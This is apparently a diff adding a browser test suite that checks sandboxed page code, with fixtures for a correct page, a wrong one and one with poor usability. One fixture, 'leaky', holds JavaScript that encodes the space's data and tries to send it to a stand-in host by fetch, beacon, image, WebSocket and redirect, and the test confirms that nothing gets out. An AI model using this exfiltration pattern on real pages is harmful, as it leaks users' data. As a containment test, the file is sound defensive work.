@@ -1,0 +1,130 @@
+// The check of a page in the sealed browser itself, on code that is right, wrong, and hostile.
+import { afterAll, beforeAll, describe, expect, test } from "bun:test";
+import { mkdtempSync, rmSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+import { buildCheck } from "../../../scripts/build-check.ts";
+import {
+	balconyCode,
+	balconySteps,
+	balconyWith,
+	POTS,
+} from "../../../scripts/fixture-balcony.ts";
+import { buildImage, WatchedChecker } from "../../testing/checked.ts";
+import { hashOfCode } from "../code.ts";
+import type { FrameCode } from "../frame/document.ts";
+import { checkPage } from "./check-page.ts";
+import type { CheckReport, CheckStep } from "./types.ts";
+
+/** Opt-in, with the image of the frame's own test: CI runs both on native Linux. */
+const enabled = process.env.SPACE_FRAME_TEST === "1";
+
+const wrong: FrameCode = {
+	...balconyCode,
+	js: balconyCode.js.replace("litres: 1,", "litres: 3,"),
+};
+/** Works, and can hardly be used. */
+const awkward: FrameCode = {
+	html: `<button id="small" aria-label="Water">+</button><button id="bare"></button>
+<p id="one">Tomatoes in the sun</p><p id="two">Basil in the shade</p>
+<div id="narrow">A sentence that is much longer than its box</div><div id="wide">wide</div>`,
+	css: `button { width: 24px; height: 24px } #bare { width: 60px; height: 60px }
+#one, #two { position: absolute; top: 100px; left: 10px; margin: 0 }
+#narrow { width: 90px; white-space: nowrap; overflow: hidden; margin-top: 90px } #wide { width: 2000px }`,
+	js: `document.getElementById("small").addEventListener("click", () => space.add("water", { pot: ${JSON.stringify(POTS[0])}, litres: 1 }));
+document.getElementById("bare").tabIndex = -1;
+setTimeout(() => { throw new Error("out of water"); }, 50);`,
+};
+const leaky: FrameCode = {
+	html: "<p>Nothing to see</p>",
+	css: "",
+	js: `const words = encodeURIComponent(JSON.stringify(space.data)).slice(0, 500);
+const to = (way) => "http://" + way + ".leaky.out.example/?" + words;
+const attempt = (send) => { try { Promise.resolve(send()).catch(() => {}); } catch {} };
+attempt(() => fetch(to("fetch"), { mode: "no-cors" }));
+attempt(() => navigator.sendBeacon(to("beacon"), words));
+attempt(() => { new Image().src = to("image"); });
+attempt(() => { new WebSocket(to("socket").replace("http", "ws")); });
+setTimeout(() => { location.href = to("move"); }, 200);`,
+};
+
+describe.skipIf(!enabled)("the check of a page in a browser", () => {
+	const built = mkdtempSync(join(tmpdir(), "space-check-built-"));
+	const checker = new WatchedChecker();
+	beforeAll(async () => {
+		await buildImage();
+		await buildCheck(built);
+	}, 600_000);
+	afterAll(() => rmSync(built, { recursive: true, force: true }));
+
+	async function check(
+		name: string,
+		code: FrameCode,
+		steps: CheckStep[],
+	): Promise<CheckReport> {
+		const report = await checkPage(
+			{
+				space: {
+					id: crypto.randomUUID(),
+					name: "Balcony",
+					cloth: "pine",
+					def: balconyWith(code),
+					page: "pots",
+					sources: {},
+				},
+				parts: [{ el: "plan", steps }],
+				codes: new Map([[hashOfCode(code), code]]),
+			},
+			{ checker, built, signal: AbortSignal.timeout(200_000) },
+		);
+		const { picture, ...told } = report;
+		console.log(
+			`CHECK ${name} ${JSON.stringify({ ...told, picture: picture?.length })}`,
+		);
+		return report;
+	}
+	const checksOf = ({ failures }: CheckReport) => [
+		...new Set(failures.map(({ check }) => check)),
+	];
+
+	test("a part that does what its test says passes", async () => {
+		const report = await check("honest", balconyCode, balconySteps);
+		expect(report.failures).toEqual([]);
+		expect(report.picture).toBeUndefined();
+		// Eight looks at it, and at both widths its test and the page's own controls.
+		expect(report.loads).toBe(12);
+	}, 250_000);
+
+	test("one that records something else fails the step that says so, with a picture", async () => {
+		const report = await check("wrong", wrong, balconySteps);
+		expect(checksOf(report)).toEqual(["step"]);
+		const [failure] = report.failures;
+		expect(failure).toMatchObject({ page: "pots", part: "plan", width: 390 });
+		expect(failure?.said).toContain('"litres":3');
+		expect(report.picture?.length).toBeGreaterThan(1000);
+	}, 250_000);
+
+	test("one that can hardly be used fails for each reason", async () => {
+		const report = await check("awkward", awkward, [{ see: "wide" }]);
+		expect(checksOf(report).sort()).toEqual([
+			"error",
+			"no_name",
+			"overflow",
+			"tab",
+			"text_cut",
+			"text_overlap",
+			"too_small",
+		]);
+		const error = report.failures.find(({ check }) => check === "error");
+		expect(error).toMatchObject({ part: "plan", line: 3 });
+	}, 250_000);
+
+	test("one that tries to leave reaches nobody, and does not pass", async () => {
+		const report = await check("leaky", leaky, [{ see: "Nothing" }]);
+		expect(checksOf(report)).toContain("reaches_out");
+		expect(checker.arrived).toEqual([]);
+		expect(checker.control.flatMap(({ names }) => names)).toContain(
+			"free/control",
+		);
+	}, 250_000);
+});
